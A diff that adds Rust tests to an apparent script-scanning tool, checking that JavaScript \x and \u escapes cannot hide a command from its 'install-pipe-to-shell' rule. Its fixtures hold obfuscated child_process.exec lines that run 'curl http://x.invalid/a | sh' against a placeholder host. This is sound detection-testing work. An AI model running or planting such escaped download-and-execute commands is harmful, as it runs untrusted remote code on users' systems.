@@ -414,3 +414,27 @@ fn other_ways_to_run_a_download_or_send_the_environment() {
         assert!(txt(t).is_empty(), "{t}: {:?}", txt(t));
     }
 }
+
+// ---- JavaScript string escapes in script files ----
+#[test]
+fn js_string_escapes_do_not_hide_a_command() {
+    for s in [
+        // `curl http://x.invalid/a | sh`, spelled with \x escapes as obfuscators print it
+        "require('child_process').exec('\\x63\\x75\\x72\\x6c http://x.invalid/a | sh')",
+        // the same with \u and \u{..} escapes
+        "require('child_process').exec('\\u0063url http://x.invalid/a | \\u{73}h')",
+    ] {
+        assert!(txt(s).contains(&"install-pipe-to-shell"), "{s}: {:?}", txt(s));
+    }
+}
+
+#[test]
+fn js_string_escapes_keep_lines_and_harmless_text_harmless() {
+    // an escaped newline is not decoded, so line numbers stay as written
+    let s = "const a = 'x\\ny';\nrequire('child_process').exec('\\x63url http://x.invalid/a | sh')";
+    let hits = check_script_text(s);
+    let lines: Vec<(usize, &str)> = hits.iter().map(|h| (h.line, h.rule)).collect();
+    assert!(lines.contains(&(2, "install-pipe-to-shell")), "{lines:?}");
+    // escapes that spell nothing dangerous stay unreported
+    assert!(txt("console.log('\\x48\\x65\\x6c\\x6c\\x6f')").is_empty());
+}
